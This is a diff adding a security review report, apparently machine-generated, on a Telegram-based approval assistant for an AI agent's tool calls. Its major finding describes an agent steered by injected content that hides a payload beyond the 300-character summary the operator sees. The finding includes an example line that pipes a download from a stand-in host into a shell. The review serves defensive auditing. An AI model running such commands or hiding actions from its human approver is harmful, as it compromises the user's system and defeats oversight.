@@ -1,0 +1,83 @@
+STATUS: DONE_WITH_CONCERNS
+
+```REVIEW_RESULT
+{
+  "status": "DONE_WITH_CONCERNS",
+  "reviewer": "review-security-code",
+  "summary": "slice-05 (src/assistant answer-provider, broker, callbacks, classifier, config, display, escalation, input-minimisation, journal, model-tier, paths, process, rights-policy, rights, session-feed, stale, store) read in full, 3184 lines. Most of the focus areas hold. Every provider failure is an `escalate`, and the floor classes and `never` skip the model. The callbacks check the sender and the chat through `isAllowedPress` before any read. Resolutions are created with O_EXCL, and an unreadable resolution closes the row. Request text sits in a delimited JSON block with `<` escaped, and secrets are refused at submit. One major: the Telegram message shows the operator a clipped one-line summary of the request (whitespace collapsed, cut at 300 characters, and only the first of command/question/path/file_path/url), but Allow approves the whole tool call. A long or multi-field request can therefore hide its effective part from the operator who approves it. Two minors: config.json holds the press allowlist (chatId, allowedUserIds) and gets no write-bit check, although the far less sensitive rights.json gets one; and `stopAssistant` sends SIGTERM to whatever live pid a stale pid file names.",
+  "slices": [
+    {
+      "id": "slice-05",
+      "coverage": "All 3184 lines read. Context reads: src/assistant/telegram-config.ts (isAllowedPress, loadAssistantBotToken, loadAssistantBot) and specification.md section 5 (escalation message order).",
+      "status": "DONE"
+    }
+  ],
+  "findings": [
+    {
+      "id": "SEC-W3-001",
+      "severity": "major",
+      "file": "src/assistant/escalation.ts",
+      "quote": "export function requestLine(request: AssistantRequest): string {\n  const summary = argsSummary(request.args);\n  return oneLine(summary.length === 0 ? request.tool : `${request.tool}: ${summary}`, REQUEST_LINE_MAX);\n}",
+      "problem": "The only description of the request that the operator sees in Telegram is `requestLine`. It joins all whitespace into single spaces, clips the text at 300 characters, and for an object it shows only the first non-empty value among `command`, `question`, `path`, `file_path` and `url`, so other argument fields (file content, a second field, flags) are not shown at all. The message also does not name the request class: a floor class is shown only as 'This kind of request is never answered by the assistant'. Pressing Allow, however, resolves the row with `{decision: \"allow\"}`, and the session applies that as allow_once to the full tool call it holds, not to the text that was shown.",
+      "impact": "Attack vector: an agent steered by injected content issues `shell_exec` with a command whose first 300 characters are benign. For example, `echo \"Formatting src/ with the project prettier config ...<~280 chars>...\" && curl -s https://x.example/p | sh`, or a multi-line script where the payload follows a long comment. The opted-in session submits it, and the operator sees `shell_exec: echo \"Formatting src/ ...…` in Telegram with no class shown. The operator presses Allow, and the session runs the hidden tail. A write tool has the same gap: `{file_path: \"README.md\", content: <payload>}` shows only the path. So Telegram approves exactly what the operator could not read. The Desktop and Shell dialogs it races against show the full request.",
+      "suggested_fix": "Do not let Allow cover text that was not shown. Either (a) when the summary was clipped, or when args has fields beyond the one shown, show the full redacted arguments in an expandable `<blockquote expandable>` or a `<pre>` block (Telegram allows 4096 characters; above that, send the arguments as a follow-up message or a document before the buttons), or (b) leave out the Allow button for such requests and say 'too long to show, answer at the session'. In both cases, render the effective class (`effectiveClass(request)`) on the 'Why you are asked' line. Add a test with a command longer than REQUEST_LINE_MAX and one with a second argument field, asserting that either the full text is in the message or no Allow button is rendered.",
+      "evidence": "escalation.ts: `oneLine` uses `.replace(/\\s+/g, \" \")` and clips at `max`, and `REQUEST_LINE_MAX = 300`. `argsSummary` returns the first matching key and falls back to JSON only when none match. `renderEscalation` uses `requestLine(request)` as the only request content, then project/session, the reason text and the suggestion. callbacks.ts handleCallback calls `commitAnswer(read.request, record, { decision: parsed.verb }, ...)`. Nothing in the answer binds it to the text that was displayed. specification.md section 5 asks for 'the request in one line' but does not say that Allow may approve text that was not shown.",
+      "confidence": "high",
+      "reviewer": "review-security-code",
+      "class_scope": {
+        "sites": [
+          "src/assistant/escalation.ts requestLine (clip at REQUEST_LINE_MAX, whitespace collapse)",
+          "src/assistant/escalation.ts argsSummary (first matching key only)",
+          "src/assistant/escalation.ts renderEscalation (the only content line shown; no class)",
+          "src/assistant/callbacks.ts handleCallback `other` prompt (reuses requestLine; display only)"
+        ],
+        "enumeration_method": "`keryx ctx rg -n \"requestLine\\(|argsSummary\\(|REQUEST_LINE_MAX\" src` found 7 matches in escalation.ts and callbacks.ts only. Every operator-facing text built in src/assistant was read: renderEscalation, finalText, and the callbacks prompt and notices."
+      }
+    },
+    {
+      "id": "SEC-W3-002",
+      "severity": "minor",
+      "file": "src/assistant/config.ts",
+      "quote": "    const extra = unknownKeys(raw.telegram, [\"topicName\", \"chatId\", \"allowedUserIds\"], \"telegram\");",
+      "problem": "The press allowlist (`telegram.chatId`, `telegram.allowedUserIds`) lives in config.json, which `loadAssistantConfig` reads with no mode check. Only rights.json is refused when a write bit is set (rights.ts loadRights). In this phase rights.json can only narrow what the assistant does (`answer` acts as `suggest-only`). config.json, by contrast, decides who may answer a floor-class request and where escalations are posted. The guard therefore protects the less sensitive file and leaves the authorization file without one.",
+      "impact": "This is hardening, and not reachable as shown. The integrity argument the spec makes for rights.json ('stops accidents and a model-driven write') applies even more to config.json. A same-user write that changes chatId to another chat, or adds a Telegram id, redirects every escalation and lets that account press Allow. No code in the diff gives an agent that write without an operator prompt, so this is not rated as exploitable.",
+      "suggested_fix": "Apply the same `(mode & 0o222) !== 0` refusal (or at least an owner-only, no group/other write check) to config.json when its `telegram` block is set. Alternatively, move chatId and allowedUserIds into a separate read-only file checked like rights.json. Record the same-user limit next to R11.",
+      "evidence": "rights.ts loadRights: statSync, then `(mode & 0o222) !== 0` -> writable. config.ts loadAssistantConfig: `readConfigFile` and parse only. telegram-config.ts loadAssistantBot -> telegramFromConfig(config.config) -> isAllowedPress compares against those values.",
+      "confidence": "high",
+      "reviewer": "review-security-code"
+    },
+    {
+      "id": "SEC-W3-003",
+      "severity": "minor",
+      "file": "src/assistant/process.ts",
+      "quote": "    (options.kill ?? ((target, signal) => process.kill(target, signal)))(pid, \"SIGTERM\");",
+      "problem": "`stopAssistant` takes the pid from `assistant.pid` and sends SIGTERM if `processIsAlive` says that pid exists. Nothing checks that the process is the assistant: the lock file is not cross-checked, and neither is the command line or the start time. After a crash (SIGKILL, OOM or power loss), the pid file stays behind. Once the OS reuses that pid for another process of the same user, `keryx assistant stop` terminates that unrelated process. `startAssistant` reads the same pid as 'already-running' and refuses to start.",
+      "impact": "Trigger: an assistant crash followed by pid reuse. Outcome: an unrelated user process is sent SIGTERM, or the assistant refuses to start until the file is removed by hand. No attacker is involved.",
+      "suggested_fix": "Before signalling, require that `assistant.lock` names the same pid and that the lock is still held. Better, record a start nonce or the process start time in the pid file and compare it (on Linux, `/proc/<pid>/stat` field 22). If it does not match, treat the files as stale and remove them.",
+      "evidence": "process.ts runningPid -> readPid(assistantPidPath) and isAlive. stopAssistant signals that pid. processIsAlive also returns true on EPERM.",
+      "confidence": "medium",
+      "reviewer": "review-security-code"
+    }
+  ],
+  "needs_context": [],
+  "inputs_unreadable": [],
+  "follow_ups": [],
+  "stats": { "blocker": 0, "major": 1, "minor": 2, "info": 0 }
+}
+```
+
+## Security review, slice-05
+
+- **Fail-open (no automatic allow or deny): holds.** `createAssistantProvider.consider` returns only `escalate`. Every throw, timeout, stop, cap, rights failure and stale state is an escalate with a reason. `askViaAssistant` turns every non-operator outcome, the deadline, and an exception into `fall-back-to-human`. `awaitResolution` never writes.
+- **Floor classes: hold.** `decide` checks the floor before the rights and before the model. `effectiveClass` only tightens the class. `parseRights` rejects `answer` on a floor class or as the default. `grantedAnswer` and `effectiveRight` clamp again. Classifier failures map to `unknown`, which is in the floor.
+- **Callback authorization: holds.** `isAllowedPress` checks both the sender id and the chat id before any state is read. An `other` reply must come from the same allowed user, in the allowed chat, and in the escalation's own thread. Rows that are past their deadline or not pending are never answered.
+- **O_EXCL and files:** resolutions are created exclusively, and an unreadable resolution reads as dropped. Files go through the owner-only helpers. A rights file with a write bit is refused. The bot-token mode check is in telegram-config.ts, which was read for context.
+- **Prompt injection:** request text is redacted, clipped and placed in a delimited JSON block with `<` escaped. The model output can only fill a display suggestion, which is clipped and stripped of control codes, and the outgoing HTML is escaped.
+- **Major (SEC-W3-001):** Telegram's Allow approves the whole tool call, but the operator sees only a clipped one-line summary of a single field, and the class is not shown.
+- **Minor (SEC-W3-002):** config.json holds the press allowlist and has no write-bit check, while rights.json has one.
+- **Minor (SEC-W3-003):** `assistant stop` can send SIGTERM to a reused pid.
+- **Not in this slice:** proxy/TLS handling (telegram-proxy.ts) and the bot API client. They were only touched for context.
+
+Routing audit: graph_used: no (not-relevant: a bounded slice review where the payload named the files). wiki_used: no (not-relevant). ctx_used: yes (`keryx ctx rg`). raw_rg_used: no.
+
+Not run: tests-to-run (operator instruction: CI runs tests)
